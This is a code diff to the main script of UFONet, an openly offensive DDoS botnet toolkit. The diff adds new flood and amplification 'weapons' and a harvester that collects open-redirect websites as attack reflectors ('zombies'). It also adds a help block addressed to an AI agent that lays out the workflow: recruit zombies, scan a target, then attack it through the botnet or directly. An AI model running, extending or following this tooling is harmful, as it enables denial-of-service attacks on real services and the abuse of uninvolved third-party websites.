@@ -13,8 +13,8 @@ import os, sys, re, traceback, random, time, threading, base64, string, math, hm
 import io, socket, ssl, json, gzip
 import urllib.request, urllib.error, urllib.parse
 
-from hashlib import sha1, sha256
 from urllib.parse import urlparse
+from core._target import target_host_port
 try:
     from Cryptodome.Cipher import AES
 except ImportError:
@@ -69,55 +69,21 @@ from core.mods.overlap import OVERLAP
 from core.mods.pinger import PINGER
 from core.mods.ufoudp import UFOUDP
 from core.mods.fraggle import FRAGGLE
+from core.mods.sackpanic import SACKPANIC
+from core.mods.getbulk import GETBULK
+from core.mods.rudy import RUDY
+from core.mods.pipeline import PIPELINE
 
 DEBUG = False # use 'True' for detailed traceback
 
 class UFONet(object):
     def __init__(self):
         self.exit_msg = 'Donate BTC (Bitcoin) to keep UFONet (https://ufonet.03c8.net) strong!' # set msg show at the end [FILO ;-)]
-        self.blackhole = '46.163.118.220' # default download/upload zombies [Blackhole] [Server] / Try [DIY] your own [Mirror]...
-        self.crypto_key = "U-NATi0n!" # default cryptkey
-        self.GIT_REPOSITORY = 'https://code.03c8.net/epsylon/ufonet' # oficial code source [OK! 22/12/2018]
-        self.GIT_REPOSITORY2 = 'https://github.com/epsylon/ufonet' # mirror source [since: 04/06/2018]
-        self.github_zombies = 'https://raw.githubusercontent.com/epsylon/ufonet/master/botnet/' # default [RAW] download/upload zombies [Blackhole] [GitHub] [DIY]
-        self.external_check_service1 = 'https://www.isitdownrightnow.com/check.php?domain='
-        self.check_tor_url = 'https://check.torproject.org/'
-        self.check_ip_service1 = 'https://api.ipify.org'
-        self.check_ip_service2 = 'https://icanhazip.com'
-        self.check_ip_service3 = 'https://ifconfig.me/ip'
-        self.agents_file = 'core/txt/user-agents.txt' # set source path to retrieve user-agents
-        self.motherships_file = 'core/txt/motherships.txt' # set source path to retrieve mothership names
-        self.zombies_file = 'botnet/zombies.txt' # set source path to retrieve [Zombies]
-        self.aliens_file = 'botnet/aliens.txt' # set source path to retrieve [Aliens]
-        self.dnss_file = 'botnet/dns.txt' # set source path to retrieve [DNSs]
-        self.droids_file = 'botnet/droids.txt' # set source path to retrieve [Droids]
-        self.ucavs_file = 'botnet/ucavs.txt' # set source path to retrieve 'ucavs'
-        self.rpcs_file = 'botnet/rpcs.txt' # set source path to retrieve 'rpcs'
-        self.ntps_file = 'botnet/ntp.txt' # set source path to retrieve [NTPs]
-        self.snmps_file = 'botnet/snmp.txt' # set source path to retrieve [SNMPs]
-        self.humans_file = 'botnet/humans.txt' # set source path to retrieve 'humans'
-        self.dorks_file = 'botnet/dorks.txt' # set source path to retrieve [Dorks]
-        self.mothership_stats_file = 'core/json/stats.json' # set source for mothership stats
-        self.timeline_file = 'docs/VERSION' # set source for code releases
-        self.links_file = "data/links.txt" # set source path to retrieve [Blackhole] [Links]
-        self.streams_file = "data/streams.txt" # set source path to retrieve [Blackhole] [Streams]
-        self.globalnet_file = "data/globalnet.txt" # set source path to retrieve [Blackhole] [Globalnet]
-        self.nodes_file = "data/nodes.txt" # set source path to retrieve [Blackhole] [Community] [Nodes]
-        self.news_file = "data/news.txt" # set source path to retrieve [Blackhole] [News]
-        self.tv_file = "data/tv.txt" # set source path to retrieve [Blackhole] [TV]
-        self.missions_file = "data/missions.txt" # set source path to retrieve [Blackhole] [Missions]
-        self.board_file = "data/board.txt" # set source path to retrieve [Blackhole] [Board]
-        self.grid_file = "data/grid.txt" # set source path to retrieve [Blackhole] [Grid]
-        self.wargames_file = "data/wargames.txt" # set source path to retrieve [Blackhole] [Wargames]
-        self.examples_file = "docs/examples.txt" # set source path to retrieve [Examples]
-        self.misc_file = "core/txt/misc.txt" # set source path to retrieve [Miscellania] cites
-        self.referer = '' # black magic
-        self.port = "8080" # default injection port
-        self.mothershipname = "core/txt/shipname.txt"
-        self.default_mothership_name = "l4m3r-lulz/0\n" # default mothership name
-        self.mothership_model_file = 'core/txt/model.txt' # set source for mothership model
-        self.warping_path = '/var/www/ufonet' # set source for warping path
-        self.warping_folder_permissions = 0o644 # set permission for warping folder
+        from core.settings import Settings
+        from dataclasses import fields as _dc_fields
+        self.settings = Settings()
+        for _f in _dc_fields(self.settings):
+            setattr(self, _f.name, getattr(self.settings, _f.name))
         f = open(self.mothership_model_file) # extract mothership model
         self.mothership_model = f.readlines()
         for model in self.mothership_model:
@@ -130,7 +96,6 @@ class UFONet(object):
         self.external = False
         self.attack_mode = False
         self.connection_failed = False
-        self.total_possible_zombies = 0
         self.herd = Herd(self)
         self.sem = False
         self.db_flash = 0 # db stress counter
@@ -168,7 +133,6 @@ class UFONet(object):
         self.ctx.check_hostname = False
         self.ctx.verify_mode = ssl.CERT_NONE
         self.nat_error_flag = "OFF"
-        self.trans_zombies = 0
         self.scanned_zombies = 0
         self.loadcheck_counter = 0
         self.loadcheck_prev_size = None
@@ -188,7 +152,6 @@ class UFONet(object):
         self.expire_timing = 30 # default expiring time per round
         self.extra_zombies_lock = False # used to lock threading flow when [ARMY] is required
         self.ac_control = [] # used by 'herd.py' to lock threading flow when [Zombies] are returning
-        self.globalnet_msg_sep = "#$#" # globalnet stream separator
 
     def mothership_baptism(self):
         if os.path.exists(self.mothershipname) == True:
@@ -243,16 +206,17 @@ class UFONet(object):
             ("    |-> TACHYON    |-> MONLIST",                 "    |-> OVERLAP     |-> PINGER"),
             ("    |-> FRAGGLE    |-> SNIPER",                  "    |-> UFOUDP      |-> SLOWREAD"),
             ("    |-> MEMCACHED  |-> CHARGEN",                 "    |-> GOLDENEYE   |-> RAPIDRESET"),
-            ("    |-> CLDAP      |-> SSDP",                    "    |-> FINFLOOD"),
-            ("    |-> QOTD       |-> TFTP",                    ""),
+            ("    |-> CLDAP      |-> SSDP",                    "    |-> PIPELINE    |-> RUDY"),
+            ("    |-> QOTD       |-> TFTP",                    "    |-> FINFLOOD"),
             ("    |-> WSDISCO    |-> COAP",                    ""),
             ("    |-> MSSQL      |-> ARMS",                    ""),
             ("    |-> PLEX       |-> NETBIOS",                 ""),
             ("    |-> RIPV1      |-> MIDDLEBOX",               ""),
+            ("    |-> SACKPANIC  |-> GETBULK",                 ""),
             ("",                                               ""),
         ]
         alien = [
-            r"                     ____                       ",
+            r"         ·          .____.            ·         ",
             r"          ||        / /\ \      ||              ",
             r"        -(00)-     + (XX) +   -(00)-            ",
             r"   ||     ||   O ==*~~~~~~*== 0 ||        ||    ",
@@ -273,29 +237,35 @@ class UFONet(object):
             r"     '.__ ____0_'.|__'--'__|.'_0____ __.'       ",
             r"    .'_.-|            YY            |-._'.      ",
         ]
-        print(alien[0])
-        print(alien[1] + sep)
-        print(alien[2] + cell("", ""))
-        for i, (lr, rr) in enumerate(rows):
-            ai = i + 3
-            left_art = alien[ai] if ai < len(alien) else " " * 48
-            print(left_art + cell(lr, rr))
-        ai = len(rows) + 3
-        left_art = alien[ai] if ai < len(alien) else " " * 48
-        print(left_art + sep)
-        ai += 1
-        left_art = alien[ai] if ai < len(alien) else " " * 48
-        empty_line = "||" + (" " * (L + 1 + R)) + "||"
-        print(left_art + empty_line)
-        ai += 1
-        left_art = alien[ai] if ai < len(alien) else " " * 48
-        url = "  -> [ UFONet: https://ufonet.03c8.net ] <-"
-        url_line = "||" + url.center(L + 1 + R) + "||"
-        print(left_art + url_line)
-        info = "   + Class: PSYoPs / " + str(self.mothership_model) + " +"
-        info = info.ljust(48)
-        print(info + empty_line)
-        print((" " * 48) + sep)
+        box = L + 1 + R
+        empty_line = "||" + (" " * box) + "||"
+        url = "-> [ UFONet: https://ufonet.03c8.net ] <-"
+        info = "+ Class: W4R-OPS / " + str(self.mothership_model) + " +"
+        box_lines = [sep, cell("", "")]
+        for lr, rr in rows:
+            box_lines.append(cell(lr, rr))
+        try:
+            from core.config import VERSION as _ver
+            ver = _ver.replace("\n", " ").strip()
+        except Exception:
+            ver = ""
+        if len(ver) > box:
+            ver = ver[:box - 3] + "..."
+        box_lines += [sep, empty_line]
+        box_lines.append("||" + url.center(box) + "||")
+        box_lines.append(("||" + ver.center(box) + "||", info))
+        box_lines.append(empty_line)
+        box_lines.append(sep)
+        pad = 1
+        ship = [""] * pad + list(alien)
+        for i, bl in enumerate(box_lines):
+            left = ship[i] if i < len(ship) else ""
+            if isinstance(bl, tuple):
+                text, cls = bl
+                leftcol = left if left.strip() else cls
+                print(leftcol.ljust(48) + text)
+            else:
+                print(left.ljust(48) + bl)
         print("")
 
     def banner(self):
@@ -359,7 +329,7 @@ class UFONet(object):
 
     def _dump_bug_report_template(self, runner_stdout):
         import platform
-        version = "2.0 (R3DST4R)"
+        version = "2.1 (W4Rr00M)"
         try:
             with open(os.path.join('docs', 'VERSION'), 'r', encoding='utf-8') as f:
                 last = [l.strip() for l in f.readlines() if l.strip() and not l.strip().startswith(('Date', '-'))]
@@ -434,18 +404,34 @@ class UFONet(object):
             if ensure('dns.resolver', 'dnspython') is None:
                 return None
             import dns.resolver
-        from core._dns_pool import random_opendns
-        try:
-            r = dns.resolver.Resolver()
-            r.nameservers = random_opendns()
-            r.timeout = 3
-            r.lifetime = 5
-            for ans in r.resolve('myip.opendns.com', 'A'):
-                ip = str(ans).strip()
-                if re.match(r'^\d+\.\d+\.\d+\.\d+$', ip):
-                    return ip
-        except Exception:
-            pass
+        from core._dns_pool import random_opendns, random_cloudflare, random_google_ns
+        ipre = re.compile(r'^\d+\.\d+\.\d+\.\d+$')
+        def _ask(nameservers, qname, rdtype, rdclass=None):
+            try:
+                r = dns.resolver.Resolver()
+                r.nameservers = nameservers
+                r.timeout = 3
+                r.lifetime = 5
+                if rdclass is not None:
+                    answers = r.resolve(qname, rdtype, rdclass=rdclass)
+                else:
+                    answers = r.resolve(qname, rdtype)
+                for ans in answers:
+                    ip = str(ans).strip().strip('"')
+                    if ipre.match(ip):
+                        return ip
+            except Exception:
+                return None
+            return None
+        # provider-diverse, DNS-only (the HTTP echo services stay as a last resort)
+        for nameservers, qname, rdtype, rdclass in (
+            (random_opendns(),    'myip.opendns.com',        'A',   None),
+            (random_cloudflare(), 'whoami.cloudflare',       'TXT', 'CH'),
+            (random_google_ns(),  'o-o.myaddr.l.google.com', 'TXT', None),
+        ):
+            ip = _ask(nameservers, qname, rdtype, rdclass)
+            if ip:
+                return ip
         return None
 
     def _public_ip_via_http(self):
@@ -506,14 +492,6 @@ class UFONet(object):
         for agent in agents:
             self.agents.append(agent)
         self.user_agent = random.choice(self.agents).strip()
-        self.search_engines = [] # available dorking search engines
-        self.search_engines.append('bing')
-        self.search_engines.append('duck')
-        self.search_engines.append('brave')
-        self.search_engines.append('mojeek')
-        self.search_engines.append('yahoo')
-        self.search_engines.append('startpage')
-        self.search_engines.append('ecosia')
         if not os.path.exists("core/json/"): # create gui json cfg files folder
             os.mkdir("core/json/")
         self.banner_welcome()
@@ -527,58 +505,42 @@ class UFONet(object):
         self.update_max_chargo(int(chargo)) # update max chargo stats
         self.generate_exit_msg() # generate random exit msg
 
-    def hmac_sha1(self, key, msg):
-        return hmac.new(key, msg, sha1).digest()
-
-    def derive_keys(self, key):
-        key = key.encode('utf-8')
-        h = sha256()
-        h.update(key)
-        h.update('cipher'.encode('utf-8'))
-        cipher_key = h.digest()
-        h = sha256()
-        h.update(key)
-        h.update('mac'.encode('utf-8'))
-        mac_key = h.digest()
-        return (cipher_key, mac_key)
-
-    def decrypt(self, key, text):
-        KEY_SIZE = 32
-        BLOCK_SIZE = 16
-        MAC_SIZE = 20
-        mode = AES.MODE_CFB
-        try:
-            iv_ciphertext_mac = base64.b64decode(text)
-        except:
-            try:
-                padding = len(text) % 4
-                if padding == 1:
-                    return ''
-                elif padding == 2:
-                    text += b'=='
-                elif padding == 3:
-                    text += b'='
-                iv_ciphertext_mac = base64.b64decode(text)
-            except TypeError:
-                return None
-        iv = iv_ciphertext_mac[:BLOCK_SIZE]
-        ciphertext = iv_ciphertext_mac[BLOCK_SIZE:-MAC_SIZE]
-        mac = iv_ciphertext_mac[-MAC_SIZE:]
-        (cipher_key, mac_key) = self.derive_keys(key)
-        expected_mac = self.hmac_sha1(mac_key, iv + ciphertext)
-        if mac != expected_mac:
-            return None
-        aes = AES.new(cipher_key, mode, iv)
-        self.decryptedtext = aes.decrypt(ciphertext)
-        try:
-            self.decryptedtext = self.decryptedtext.decode('utf-8')
-        except:
-            pass
-
     def run(self, opts=None):
         if opts:
             self.create_options(opts)
         options = self.options
+
+        if options.ai_agent:
+            print("""
+=== UFONet 2.1 [W4R] W4Rr00M -- context for an AI agent ===
+
+UFONet - is a free software, P2P and cryptographic -disruptive toolkit- that allows to
+perform DoS and DDoS attacks; on the Layer 7 (APP/HTTP) through the exploitation of Open
+Redirect vectors on third-party websites to act as a botnet and on the Layer3 (Network)
+abusing the protocol.
+
+MODEL: a 'zombie' is a third-party web app abused as a traffic reflector (e.g. an
+open redirector); your 'botnet' is the list of validated zombies in
+'botnet/zombies.txt'. An attack either routes traffic through the botnet (-a) or
+fires a weapon straight at the target (-m). There are 40+ 'weapons': HTTP layer-7,
+TCP/UDP floods and UDP amplification.
+
+WORKFLOW:
+ 1) Recruit zombies:
+      ./ufonet --harvest 'site.com'    harvest candidate zombies from web archives
+      ./ufonet -t botnet/zombies.txt   validate them (only the vulnerable are kept)
+ 2) Recon a target:
+      ./ufonet -i <url>                inspect (web-server recon, biggest file)
+      ./ufonet --xray <url>            TCP SYN port scan  [needs root/sudo]
+ 3) Stress-test a target:
+      ./ufonet -a <url> -r <rounds>    attack through the botnet
+      ./ufonet -m <host> --loic 50     fire weapon(s) directly, no botnet needed
+ 4) Coordinate:  ./ufonet --gui        graphical 'War Room' deck
+
+OPTIONS: -r rounds, --threads, --timeout, --proxy, --tor, --force-ssl, --force-yes.
+Full reference: ./ufonet --help    Examples: ./ufonet --examples
+""")
+            return
 
         options.download = False
         options.upload = False
@@ -630,18 +592,6 @@ class UFONet(object):
             except:
                 print("Cannot reach TOR checker system!. Are you correctly connected?\n")
                 sys.exit(2) # return
-
-        # list available search engines
-        if options.list_engines:
-            self.banner()
-            print("\n[Info] [AI] Available search engines for dorking ('--se <name>'):")
-            print('='*48)
-            for e in self.search_engines:
-                print("  + " + e)
-            print('='*48)
-            print("\n[Info] [AI] Total: " + str(len(self.search_engines)) + " engines\n")
-            print("[Info] [AI] Use 'all' or '--sa' to search across every engine. Use '--sax NAME' to exclude one.\n")
-            return
 
         # run the UFONet test suite
         if options.testufonet:
@@ -806,170 +756,23 @@ class UFONet(object):
                 print(e.strip('\n'))
             return
 
-        # check EUID when running UFOSYN (root required for open 'raw sockets') / GUI will invoke 'sudo' directly
-        if options.ufosyn:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [UFOSYN] (--ufosyn) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args) 
-                except:
-                    pass # keep running, but UFOSYN will fail
-
-        # check EUID when running SPRAY (root required)
-        if options.spray:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [SPRAY] (--spray) not started as root...\n")
+        for _sel, _name, _flag in (
+            (options.ufosyn, "UFOSYN", "--ufosyn"), (options.spray, "SPRAY", "--spray"),
+            (options.smurf, "SMURF", "--smurf"), (options.fraggle, "FRAGGLE", "--fraggle"),
+            (options.xmas, "XMAS", "--xmas"), (options.ufoack, "UFOACK", "--ufoack"),
+            (options.uforst, "UFORST", "--uforst"), (options.droper, "DROPER", "--droper"),
+            (options.overlap, "OVERLAP", "--overlap"), (options.pinger, "PINGER", "--pinger"),
+            (options.ufoudp, "UFOUDP", "--ufoudp"), (options.nuke, "NUKE", "--nuke"),
+            (options.tachyon, "TACHYON", "--tachyon"), (options.monlist, "MONLIST", "--monlist"),
+            (options.sniper, "SNIPER", "--sniper")):
+            if _sel and self.checkeuid() != 0:
+                print("[Info] [AI] [Control] [" + _name + "] (" + _flag + ") not started as root...\n")
                 try:
                     args = ['sudo', sys.executable] + sys.argv + [os.environ]
                     os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but SPRAY will fail
-
-        # check EUID when running SMURF (root required)
-        if options.smurf:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [SMURF] (--smurf) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but SMURF will fail
-
-        # check EUID when running FRAGGLE (root required)
-        if options.fraggle:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [FRAGGLE] (--fraggle) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but FRAGGLE will fail
-
-        # check EUID when running XMAS (root required)
-        if options.xmas:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [XMAS] (--xmas) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but XMAS will fail
-
-        # check EUID when running UFOACK (root required)
-        if options.ufoack:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [UFOACK] (--ufoack) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but UFOACK will fail
-
-        # check EUID when running UFORST (root required)
-        if options.uforst:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [UFORST] (--uforst) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but UFORST will fail
-
-        # check EUID when running DROPER (root required)
-        if options.droper:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [DROPER] (--droper) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but DROPER will fail
-
-        # check EUID when running OVERLAP (root required)
-        if options.overlap:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [OVERLAP] (--overlap) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but OVERLAP will fail
-
-        # check EUID when running PINGER (root required)
-        if options.pinger:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [PINGER] (--pinger) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but PINGER will fail
-
-        # check EUID when running UFOUDP (root required)
-        if options.ufoudp:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [UFOUDP] (--ufoudp) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but UFOUDP will fail
-
-        # check EUID when running NUKE (root required)
-        if options.nuke:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [NUKE] (--nuke) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but NUKE will fail
-
-        # check EUID when running TACHYON (root required)
-        if options.tachyon:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [TACHYON] (--tachyon) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but TACHYON will fail
-
-        # check EUID when running MONLIST (root required)
-        if options.monlist:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [MONLIST] (--monlist) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but MONLIST will fail
-
-        # check EUID when running SNIPER (root required)
-        if options.sniper:
-            euid = self.checkeuid()
-            if euid != 0:
-                print("[Info] [AI] [Control] [SNIPER] (--sniper) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass # keep running, but SNIPER will fail
+                except Exception:
+                    pass
+                break
 
         # mod-only target: -m takes precedence over -a, and forces exit after firing (no zombie flow)
         _mod_target = getattr(options, 'mod_target', None)
@@ -1011,7 +814,7 @@ class UFONet(object):
                 else:
                     self.banner()
                     print("\n[Error] [AI] No real zombies found in botnet/zombies.txt (all placeholders).")
-                    print("[Info] [AI] Populate it via dorking: ./ufonet -s 'page.php?url=' (or --auto-search / --sd botnet/dorks.txt)")
+                    print("[Info] [AI] Populate it harvesting: ./ufonet --harvest 'site.com'")
                     print("[Info] [AI] -> Skipping open-redirect attack; Extra Attack(s) (if any) will still run directly against the target.\n")
             except Exception:
                 if DEBUG:
@@ -1053,6 +856,8 @@ class UFONet(object):
             ('mssql',     options.mssql,     'MSSQL',     MSSQL),
             ('middlebox', options.middlebox, 'MIDDLEBOX', MIDDLEBOX),
             ('finflood',  options.finflood,  'FINFLOOD',  FINFLOOD),
+            ('sackpanic', options.sackpanic, 'SACKPANIC', SACKPANIC),
+            ('getbulk',   options.getbulk,   'GETBULK',   GETBULK),
             ('arms',      options.arms,      'ARMS',      ARMS),
             ('plex',      options.plex,      'PLEX',      PLEX),
             ('netbios',   options.netbios,   'NETBIOS',   NETBIOS),
@@ -1076,6 +881,8 @@ class UFONet(object):
             'arms': 'botnet/arms.txt', 'plex': 'botnet/plex.txt',
             'netbios': 'botnet/netbios.txt', 'ripv1': 'botnet/ripv1.txt',
             'finflood': None,
+            'sackpanic': None,
+            'getbulk': 'botnet/snmp.txt',
         }
         _v2_threads = []
         for _flag, _val, _label, _cls in _v2_raw:
@@ -1105,6 +912,8 @@ class UFONet(object):
             ('rapidreset', options.rapidreset, 'RAPIDRESET', RAPIDRESET),
             ('slowread',   options.slowread,   'SLOWREAD',   SLOWREAD),
             ('goldeneye',  options.goldeneye,  'GOLDENEYE',  GOLDENEYE),
+            ('rudy',       options.rudy,       'RUDY',      RUDY),
+            ('pipeline',   options.pipeline,   'PIPELINE',  PIPELINE),
         ]
         for _flag, _val, _label, _cls in _v2_http:
             if _val and _attack_target:
@@ -1204,471 +1013,44 @@ class UFONet(object):
                 print("[Info] [AI] zombie attack still running (long-tail) -> [exiting after summary]")
             sys.stdout.flush()
             os._exit(0)
-        if _legacy_fired and not (options.target or options.search or options.dorks or options.autosearch or options.target_list or options.testall or options.testoffline or options.test or options.attackme):
+        if _legacy_fired and not (options.target or options.target_list or options.testall or options.testoffline or options.test or options.attackme or options.harvest):
             return
 
-        # search for [Zombies] on search engines results (dorking)
-        if options.search:
-            zombies = []
-            if options.engine:
-                engine = options.engine
-            else:
-                engine = "duck" # default search engine
+        # harvest [Zombies] (open-redirect) from web archives for a target domain
+        if options.harvest:
+            from core._harvest import harvest as _harvest_urls, load_params as _harvest_params
             try:
-                self.banner()
-                if not os.path.exists(self.humans_file) == True:
-                    f = open(self.humans_file, 'w')
-                    f.close()
-                lf = open(self.humans_file, 'r')
-                restored = lf.readlines()
-                zombies_restored = len(restored)
-                lf.close()
-                lz = open(self.zombies_file, 'r')
-                zombies_army = lz.readlines()
-                for zombie in zombies_army:
-                    zombies.append(zombie) # add zombies from army to the zombies pool
-                lz.close()
-                if len(restored) > 0:
-                    print("\n[Info] [AI] You have [" + str(len(restored)) + " possible zombies] stored from a previous search...\n")
-                    if not self.options.forceyes:
-                        backup_reply = input("[AI] Do you want to resume it? (NOTE: If not, this DATA will be REMOVED) (Y/n)\n")
-                        print('-'*25)
-                    else:
-                        backup_reply = "Y"
-                    if backup_reply == "n" or backup_reply == "N":
-                        print("\n[Info] [AI] Removing data stored and starting a new search...\n")
-                        os.remove(self.humans_file)
-                        zombies_restored = 0 # flush zombies restored
-                        print('-'*25 + "\n")
-                    else:
-                        print("\n[Info] [AI] Restoring data and starting a new search...\n")
-                        print('-'*25 + "\n")
-                        for zombie in restored:
-                            zombies.append(zombie) # add previous data to zombies pool
-                if options.allengines:
-                    if options.ex_engine: # exclude some search engines manually
-                        exclude = options.ex_engine.split(",")
-                        for ex in exclude:
-                            ex = ex.lower()
-                            if ex in self.search_engines:
-                                if len(self.search_engines) == 1: # at least one should make it
-                                    pass
-                                else:
-                                    self.search_engines.remove(ex)
-                    for e in self.search_engines:
-                        engine = e
-                        print('='*44)
-                        print(("\n[AI] Searching for zombies using: "+engine+'\n'))
-                        print('='*44 + '\n')
-                        self.options.engine = engine
-                        try:
-                            zombies_chain = self.search_zombies(dork='', zombies_found=zombies)
-                            if zombies_chain != None:
-                                for zombie in zombies_chain:
-                                    if zombie not in zombies: # evade possible repetitions
-                                        zombies.append(zombie)
-                        except:
-                            if zombies: # backup all new zombies found to file in case of exception
-                                for zombie in zombies:
-                                    if zombie+os.linesep not in restored: # only append new zombies found
-                                        with open(self.humans_file, "a") as f:
-                                            f.write(str(zombie+os.linesep))
-                else:
-                    if restored:
-                        print('='*44)
-                    print(("\n[AI] Searching for zombies using: "+engine+"\n"))
+                targets = [t.strip() for t in options.harvest.replace(',', ' ').split() if t.strip()]
+                params = _harvest_params()
+                zombies = []
+                for dom in targets:
+                    print('='*44)
+                    print("\n[AI] Harvesting 'zombies' (open-redirect) from web archives: " + dom + "\n")
                     print('='*44 + '\n')
-                    if restored: # from restored file
-                        try:
-                            zombies_chain = self.search_zombies(dork='', zombies_found=zombies)
-                            if zombies_chain != None:
-                                for zombie in zombies_chain:
-                                    if zombie not in zombies: # evade possible repetitions
-                                        zombies.append(zombie)
-                        except:
-                            if zombies: # backup all new zombies found to file in case of exception
-                                for zombie in zombies:
-                                    if zombie+os.linesep not in restored: # only append new zombies found
-                                        with open(self.humans_file, "a") as f:
-                                            f.write(str(zombie+os.linesep))
-                    else:
-                        try:
-                            zombies = self.search_zombies(dork='', zombies_found=zombies)
-                        except:
-                            if zombies: # backup all new zombies found to file in case of exception
-                                for zombie in zombies:
-                                    if zombie+os.linesep not in restored: # only append new zombies found
-                                        with open(self.humans_file, "a") as f:
-                                            f.write(str(zombie+os.linesep))
-                total_restored = zombies_restored
-                new_zombies = 0 # new zombies counter
-                f = open(self.zombies_file, 'r')
-                zz = f.readlines()
-                f.close()
-                zombies_found = []
-                for z in zombies:
-                    if z.endswith(os.linesep):
-                        z = z.replace(os.linesep, "")
-                    if z not in zz and z+os.linesep not in zz:
-                        new_zombies = new_zombies + 1
-                        zombies_found.append(z)
+                    cands = _harvest_urls(dom, params=params, log=lambda m: print(m))
+                    print("\n[Info] [AI] " + str(len(cands)) + " candidate(s) from " + dom + "\n")
+                    for c in cands:
+                        if c not in zombies:
+                            zombies.append(c)
+                f = open(self.zombies_file, 'r'); zz = f.read().splitlines(); f.close()
+                zombies_found = [z for z in zombies if z not in zz]
                 print('='*62)
                 print("\n- Victims found:", len(zombies_found), "\n")
-                print("    - Restored:", total_restored)
-                print("    - Dorked:", abs(len(zombies_found) - total_restored), "\n")
-                print('-'*32)
-                print("\n- NEW possible zombies (NOT present in your army):", new_zombies, "\n")
                 print('='*62 + '\n')
-                if len(zombies) > 0:
+                if zombies_found:
                     if not self.options.forceyes:
-                        check_backup_reply = input("[AI] Do you want to save the results for a future search? (Y/n)\n")
-                        print('-'*25)
+                        reply = input("[AI] Do you want to check if NEW possible zombies are valid? (Y/n)\n")
                     else:
-                        check_backup_reply = "Y"
-                    if check_backup_reply == "n" or check_backup_reply == "N":
-                        if os.path.isfile(self.humans_file): 
-                            os.remove(self.humans_file) # remove search backup file (keeping love from shadows!)
-                        print("\n[Info] [AI] Temporal data correctly removed...\n")
-                    else:
-                        with open(self.humans_file, "w") as f:
-                            for z in zombies_found:
-                                if z.endswith(os.linesep):
-                                    z = z.replace(os.linesep, "")
-                                if z not in zz or z+os.linesep not in zz:
-                                    f.write(z+os.linesep)
-                        f.close()
-                        print("\n[Info] [AI] Correctly saved at: 'botnet/humans.txt'\n")
-                    print('-'*25 + "\n")
-                if new_zombies and new_zombies > 0:
-                    if not self.options.forceyes:
-                        check_url_link_reply = input("[AI] Do you want to check if NEW possible zombies are valid? (Y/n)\n")
-                        print('-'*25 + "\n")
-                    else:
-                        check_url_link_reply = "Y"
-                    if check_url_link_reply == "n" or check_url_link_reply == "N":
-                        print("[AI] "+self.exit_msg+"\n")
-                        pass
-                    else:
+                        reply = "Y"
+                    if reply not in ("n", "N"):
                         print("\n" + '='*44)
-                        test = self.testing(zombies_found)
+                        self.testing(zombies_found)
                 else:
                     print("[Info] [AI] NOT any NEW possible zombies found -> [Exiting!]\n")
             except Exception:
-                print(("\n[Error] [AI] Something wrong searching using: "+engine+"\n"))
+                print("\n[Error] [AI] Something wrong harvesting!\n")
                 if DEBUG == True:
                     traceback.print_exc()
-
-        # search for [Zombies] from a list of [Dorks]
-        if options.dorks:
-            if options.engine:
-                engine = options.engine
-            else:
-                engine = "duck" # default search engine
-            try:
-                dorks = self.extract_dorks()
-                if not dorks:
-                    return
-                zombies = []
-                self.banner()
-                if not os.path.exists(self.humans_file) == True:
-                    f = open(self.humans_file, 'w')
-                    f.close()
-                lf = open(self.humans_file, 'r')
-                restored = lf.readlines()
-                zombies_restored = len(restored)
-                lf.close()
-                lz = open(self.zombies_file, 'r')
-                zombies_army = lz.readlines()
-                for zombie in zombies_army:
-                    zombies.append(zombie) # add zombies from army to the zombies pool
-                lz.close()
-                if len(restored) > 0:
